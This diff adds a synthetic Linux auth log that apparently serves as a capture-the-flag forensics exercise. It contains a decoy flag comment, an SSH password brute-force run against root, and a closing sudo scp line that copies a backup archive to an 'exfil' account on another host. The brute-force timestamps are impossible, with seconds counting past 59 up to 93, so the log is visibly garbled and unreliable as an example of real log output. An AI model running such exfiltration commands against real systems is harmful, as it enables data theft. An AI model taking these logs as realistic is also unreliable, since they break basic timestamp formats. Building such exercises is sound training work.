@@ -1,0 +1,61 @@
+Apr  9 23:30:15 auth-server sshd[28471]: Accepted password for jdoe from 192.168.1.23 port 55432 ssh2
+Apr  9 23:30:16 auth-server sshd[28471]: pam_unix(sshd:session): session opened for user jdoe by (uid=0)
+Apr  9 23:32:44 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49213 ssh2
+Apr  9 23:32:45 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49214 ssh2
+Apr  9 23:32:46 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49215 ssh2
+Apr  9 23:32:47 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49216 ssh2
+Apr  9 23:32:48 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49217 ssh2
+Apr  9 23:32:49 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49218 ssh2
+Apr  9 23:32:50 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49219 ssh2
+Apr  9 23:32:51 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49220 ssh2
+Apr  9 23:32:52 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49221 ssh2
+Apr  9 23:32:53 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49222 ssh2
+Apr  9 23:32:54 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49223 ssh2
+Apr  9 23:32:55 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49224 ssh2
+Apr  9 23:32:56 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49225 ssh2
+Apr  9 23:32:57 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49226 ssh2
+Apr  9 23:32:58 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49227 ssh2
+Apr  9 23:32:59 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49228 ssh2
+Apr  9 23:32:60 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49229 ssh2
+Apr  9 23:32:61 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49230 ssh2
+Apr  9 23:32:62 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49231 ssh2
+Apr  9 23:32:63 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49232 ssh2
+Apr  9 23:32:64 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49233 ssh2
+Apr  9 23:32:65 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49234 ssh2
+Apr  9 23:32:66 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49235 ssh2
+Apr  9 23:32:67 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49236 ssh2
+Apr  9 23:32:68 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49237 ssh2
+Apr  9 23:32:69 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49238 ssh2
+Apr  9 23:32:70 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49239 ssh2
+Apr  9 23:32:71 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49240 ssh2
+Apr  9 23:32:72 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49241 ssh2
+Apr  9 23:32:73 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49242 ssh2
+Apr  9 23:32:74 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49243 ssh2
+Apr  9 23:32:75 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49244 ssh2
+Apr  9 23:32:76 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49245 ssh2
+Apr  9 23:32:77 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49246 ssh2
+Apr  9 23:32:78 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49247 ssh2
+Apr  9 23:32:79 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49248 ssh2
+Apr  9 23:32:80 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49249 ssh2
+Apr  9 23:32:81 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49250 ssh2
+Apr  9 23:32:82 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49251 ssh2
+Apr  9 23:32:83 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49252 ssh2
+Apr  9 23:32:84 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49253 ssh2
+Apr  9 23:32:85 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49254 ssh2
+Apr  9 23:32:86 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49255 ssh2
+Apr  9 23:32:87 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49256 ssh2
+Apr  9 23:32:88 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49257 ssh2
+Apr  9 23:32:89 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49258 ssh2
+Apr  9 23:32:90 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49259 ssh2
+Apr  9 23:32:91 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49260 ssh2
+Apr  9 23:32:92 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49261 ssh2
+Apr  9 23:32:93 auth-server sshd[28512]: Failed password for root from 10.0.0.99 port 49262 ssh2
+Apr  9 23:45:01 auth-server sshd[28677]: Accepted password for administrator from 10.0.0.5 port 49821 ssh2
+Apr  9 23:45:02 auth-server sshd[28677]: pam_unix(sshd:session): session opened for user administrator by (uid=0)
+Apr  9 23:46:30 auth-server sudo[28701]: administrator : TTY=pts/2 ; PWD=/home/administrator ; USER=root ; COMMAND=/bin/cat /flag.txt
+Apr  9 23:46:31 auth-server sudo[28701]: pam_unix(sudo:session): session opened for user root by administrator(uid=0)
+Apr  9 23:46:32 auth-server sudo[28701]: pam_unix(sudo:session): session closed for user root
+# CYSA{fake_flag_in_sudo_logs_you_are_going_in_circles}
+Apr  9 23:50:10 web-server sshd[28934]: Accepted password for svc_deploy from 10.0.0.5 port 55213 ssh2
+Apr  9 23:50:11 web-server sshd[28934]: pam_unix(sshd:session): session opened for user svc_deploy by (uid=0)
+Apr  9 23:55:22 web-server sudo[29102]: svc_deploy : TTY=pts/3 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/scp /data/backup.tar.gz exfil@192.168.1.100:/var/www/html/
